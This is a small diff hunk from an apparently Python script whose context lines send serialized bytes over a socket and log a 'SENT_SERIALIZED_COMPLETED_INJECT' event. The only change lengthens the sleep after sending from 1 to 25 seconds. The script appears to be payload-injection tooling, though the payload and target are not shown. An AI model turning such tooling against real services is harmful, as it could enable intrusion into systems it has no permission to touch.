@@ -87,7 +87,7 @@ while time.time()<end:
                         s.sendall(bytes(out)+raw); L("SENT_SERIALIZED_COMPLETED_INJECT")
                     except Exception as e:
                         L("PAYLOAD_ERR "+str(e)[:120])
-                    time.sleep(1); break
+                    time.sleep(25); break
         except Exception as e:
             L(f"ERR {type(e).__name__} {str(e)[:80]}")
         finally:
